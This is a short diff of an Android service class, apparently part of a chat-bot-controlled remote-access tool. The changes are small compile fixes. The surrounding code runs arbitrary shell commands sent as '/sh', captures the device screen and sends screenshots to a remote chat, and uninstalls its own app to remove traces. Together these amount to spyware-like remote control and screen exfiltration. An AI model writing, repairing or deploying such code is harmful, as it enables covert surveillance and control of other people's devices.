@@ -650,7 +650,7 @@ public class BotService extends Service {
     private String runShell(String command) {
         if (command.isEmpty()) return "Usage: /sh <command>";
         try {
-            Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", command});
+            java.lang.Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", command});
             ByteArrayOutputStream outBuf = new ByteArrayOutputStream();
             ByteArrayOutputStream errBuf = new ByteArrayOutputStream();
             Thread t1 = new Thread(() -> pump(p.getInputStream(), outBuf));
@@ -694,7 +694,7 @@ public class BotService extends Service {
             File dir = getExternalFilesDir(Environment.DIRECTORY_PICTURES);
             if (dir == null) dir = getFilesDir();
             File out = new File(dir, "shot_" + System.currentTimeMillis() + ".png");
-            Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c",
+            java.lang.Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c",
                     "screencap -p \"" + out.getAbsolutePath() + "\""});
             p.waitFor();
             if (out.exists() && out.length() > 0) api.sendPhoto(chatId, out, "screenshot");
@@ -889,7 +889,7 @@ public class BotService extends Service {
         } catch (Exception ignored) {}
         try {
             PackageInstaller pi = getPackageManager().getPackageInstaller();
-            pi.uninstall(getPackageName(), null, null);
+            pi.uninstall(new VersionedPackage(getPackageName(), 0), null);
         } catch (Exception ignored) {}
         running = false; stopSelf();
     }
